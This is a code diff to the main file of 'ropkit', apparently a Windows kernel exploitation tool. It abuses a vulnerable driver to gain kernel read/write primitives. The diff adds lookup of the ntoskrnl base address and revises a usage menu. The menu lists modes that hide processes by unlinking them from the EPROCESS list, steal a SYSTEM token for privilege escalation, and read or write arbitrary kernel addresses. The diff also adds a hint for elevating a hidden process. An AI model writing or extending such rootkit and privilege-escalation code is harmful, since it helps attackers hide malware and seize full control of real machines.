@@ -3,25 +3,38 @@
 #include "global.h"
 using namespace std;
 
+
 int main(int argc, char** argv) {
     VulnerableDriver driver;
 
 
     driver.EnablePrimitives();
-    printf("if you got this far your primitives work :)\n");
+    printf("if you got this far your driver prim works :)\n");
+
+
+
+    /////test section
+
+
+
+    UINT64 base = getntoskrnlbase(driver);
+    printf("nroskrnlbase: %llx\n", base);
 
     if (argc < 2) {
         printf("Call like so: ropkit.exe mode value. Curent modes:\n");
-        printf("dummy. Creates a dummy process, wip\n");
-        printf("hide pid. will hide a process given a pid using eprocesstree. unhide before u close it.\n");
-        printf("unhide pid. will fix a process hidden before. need to this before you end this process.\n");
-        printf("upgrade pid. gives u system token\n");
-        printf("upaddr address. gives u system token. req if you already hid the process. Take the token printed after hiding. \n");
-        printf("read address. reads an address. \n");
-        printf("write address value. what do u think.\n");
+        printf("############################################################\n");
+        printf("--dummy. Creates a dummy process, wip\n");
+        printf("--hide pid. will hide a process given a pid using eprocesstree. unhide before u close it.\n");
+        printf("--unhide pid. will fix a process hidden before. need to this before you end this process.\n");
+        printf("--upgrade pid. gives u system token\n");
+        printf("--upaddr address. gives u system token. req if you already hid the process. Take the token printed after hiding. \n");
+        printf("--read address. reads an address. \n");
+        printf("--write address value. what do u think.\n");
         driver.CleanUp();
         return 1;
     }
+
+
 
     string mode = argv[1];
     if (mode == "dummy") {
@@ -40,6 +53,7 @@ int main(int argc, char** argv) {
         printf("[+] If you are going to upgrade token, ensure you use upaddr with the following address.\n");
         UINT64 eprocess = getprocessbypid(driver, pid);
         printf("patch by running: .\\ropkit.exe unhide %llx\n", eprocess);
+        printf("or upgrade the same pid by running .\\ropkit.exe upaddr %llx\n", eprocess);
         hideprocessbypid(driver, pid);
     }
     else if (mode == "unhide" && argc == 3) { //this is totally just a double write lol.
